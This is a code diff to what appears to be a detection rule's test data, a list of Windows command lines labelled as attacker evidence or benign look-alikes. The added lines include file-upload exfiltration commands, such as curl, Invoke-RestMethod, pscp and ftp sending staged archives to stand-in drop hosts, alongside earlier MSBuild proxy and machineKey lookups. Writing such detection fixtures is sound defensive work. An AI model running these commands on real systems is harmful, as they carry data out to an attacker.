@@ -86,6 +86,9 @@ const COMMANDS = [
   ["ev-proxy", "MSBuild.exe", "MSBuild.exe C:\\ProgramData\\DeviceHealth\\project.xml"], ["", "MSBuild.exe", "MSBuild.exe C:\\Users\\j.example\\source\\shop\\shop.csproj /p:Configuration=Release"], ["", "MSBuild.exe", "MSBuild.exe C:\\ProgramData\\Jenkins\\.jenkins\\workspace\\shop\\build.xml"],
   ["ev-machine-key", "findstr.exe", "findstr /S machineKey C:\\inetpub\\wwwroot\\web.config"], ["", "powershell.exe", "powershell Update-SPMachineKey -WebApplication https://intranet.example.test"], ["", "icacls.exe", "icacls C:\\ProgramData\\Microsoft\\Crypto\\RSA\\MachineKeys"],
   ["", "powershell.exe", "powershell Import-PfxCertificate -Flags MachineKeySet"],
+  ["ev-sent-command", "curl.exe", "curl.exe -T C:\\ProgramData\\a.7z https://files.example/in/"], ["ev-sent-command", "curl.exe", "curl -s -F \"file=@C:\\ProgramData\\b.zip\" https://files.example/up"], ["", "curl.exe", "curl -T build.zip https://10.0.0.8/builds/"], ["", "curl.exe", "curl -fsS https://files.example/status"],
+  ["ev-sent-command", "powershell.exe", "powershell Invoke-RestMethod -Uri https://files.example/up -Method Put -InFile C:\\ProgramData\\c.zip"], ["", "powershell.exe", "powershell Invoke-RestMethod https://files.example/api -Method Post -Body $body"],
+  ["ev-sent-command", "pscp.exe", "pscp.exe -batch C:\\ProgramData\\d.7z drop@203.0.113.60:in/"], ["", "scp.exe", "scp C:\\Tools\\a.zip j.example@10.0.0.31:/srv/"], ["ev-sent-command", "ftp.exe", "ftp -n -s:C:\\ProgramData\\f.txt"], ["", "ftp.exe", "ftp files.example"],
 ];
 
 // What a server program started: [is it told, what started it, the program, the command, the account]. The rule makes one finding for each server.
